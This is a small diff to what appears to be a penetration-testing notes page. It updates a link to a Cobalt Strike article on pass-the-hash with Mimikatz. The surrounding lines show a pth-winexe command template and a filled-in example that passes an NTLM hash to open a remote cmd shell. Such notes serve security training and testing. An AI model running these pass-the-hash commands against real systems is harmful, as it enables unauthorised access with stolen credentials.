@@ -154,7 +154,7 @@ Plink.exe&#x20;
   * \# pth-winexe -U \[NTLM hash] \[SMB share] \[command to execute
   * \# pth-winexe -U offsec%aad3b435b51404eeaad3b435b51404ee:2892d26cdf84d7a70e2eb3b9f05c425e //10.11.0.22 cmd
 * [Performing Pass-the-hash Attacks With Mimikatz](https://netwrix.com/en/resources/blog/passing-the-hash-with-mimikatz/)
-* [How to Pass-the-Hash with Mimikatz](https://blog.cobaltstrike.com/2015/05/21/how-to-pass-the-hash-with-mimikatz/)
+* [How to Pass-the-Hash with Mimikatz](https://www.cobaltstrike.com/blog/how-to-pass-the-hash-with-mimikatz)
 * _PTFM: Metasploit/Empire Pass-the-hash - pg. 52_
 {% endtab %}
 
